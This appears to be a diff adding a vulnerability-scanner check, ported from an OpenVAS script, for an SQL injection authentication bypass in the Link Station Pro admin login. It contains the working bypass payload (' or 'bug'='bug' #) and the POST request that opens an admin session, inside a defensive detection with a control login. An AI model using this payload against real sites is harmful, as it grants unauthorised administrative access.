@@ -1,0 +1,122 @@
+# Link Station Pro — SQL injection authentication bypass on the admin login (index.php)
+#
+# The admin login form of Link Station Pro builds its SQL query from the username and password fields without
+# escaping them, so a quote-or-true condition logs in without valid credentials.
+#
+# Detection (QoD 75, intrusive: it opens an admin session, nothing is changed): under /admin, /link,
+# /linkstation and the web root, index.php must show the "Link Station Pro Admin Management Login" page; then
+# POST op=adminlogin with username and password set to ' or 'bug'='bug' # must answer with the page
+# "You have now logged in to the Link Station Pro Admin Area", while a login with random credentials must not.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_link_station_pro_sql_inj_n_xss_vuln.nasl (GPL-2.0-only); same
+# requests. Improvement over the NASL: the control login with random credentials rules out a page that
+# prints the success text whatever is sent. The XSS also mentioned for this product is not covered: the
+# source only sends the login request.
+uid: bdacf24f-ed14-468a-954b-dd499db968d7
+name: "Link Station Pro admin login SQL injection authentication bypass"
+description: |
+  The admin login of Link Station Pro builds its SQL query from the submitted username and password without
+  escaping them, so a quote-or-true condition in both fields logs in without valid credentials.
+
+  This check looks for the admin login page under the usual install paths, submits the login form with a
+  quote-or-true condition in both fields, and reports the issue when the reply says the admin area was
+  entered while a login with random credentials does not. An admin session is opened but nothing is changed.
+cves: []
+severity: high
+category: auth-bypass
+confidence_base: 0.30
+tags: [link-station-pro, sqli, auth-bypass, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2011/gb_link_station_pro_sql_inj_n_xss_vuln.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/50629"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/admin", "/link", "/linkstation", ""]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-bypass
+    action: set_var
+    var_name: bypass
+    var_value: {status: 0, body: ""}
+
+  - id: login-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: page
+
+  - id: gate
+    action: script
+    store_as: g
+    code: |
+      #{ ok: page.status == 200 && type_of(page.body) == "string" && stridx(page.body, ">Link Station Pro Admin Management Login<") >= 0 }
+
+  - id: control-login
+    action: http_request
+    method: POST
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: "op=adminlogin&username={{sc.ctl}}&password={{sc.ctl}}"
+    condition: "g.ok"
+    store_as: ctl
+
+  - id: bypass-login
+    action: http_request
+    method: POST
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: "op=adminlogin&username=%27+or+%27bug%27%3D%27bug%27+%23&password=%27+or+%27bug%27%3D%27bug%27+%23"
+    condition: "g.ok"
+    store_as: bypass
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let ok = |r| r.status == 200 && type_of(r.body) == "string" && stridx(r.body, ">You have now logged in to the Link Station Pro Admin Area<") >= 0;
+      #{ ok: g.ok && ctl.status == 200 && !ok.call(ctl) && ok.call(bypass) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Link Station Pro admin login SQL injection authentication bypass"
+        description: "Submitting the admin login form with a quote-or-true SQL condition in the username and password logged in to the Link Station Pro admin area, while a login with random credentials did not: the login query is injectable and the authentication can be bypassed."
+        remediation: "Upgrade Link Station Pro to a release that escapes the login fields, or remove the application, and restrict access to its admin area."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{dir}}/index.php op=adminlogin with a quote-or-true condition returned the admin area page; random credentials did not"
+      stop: true
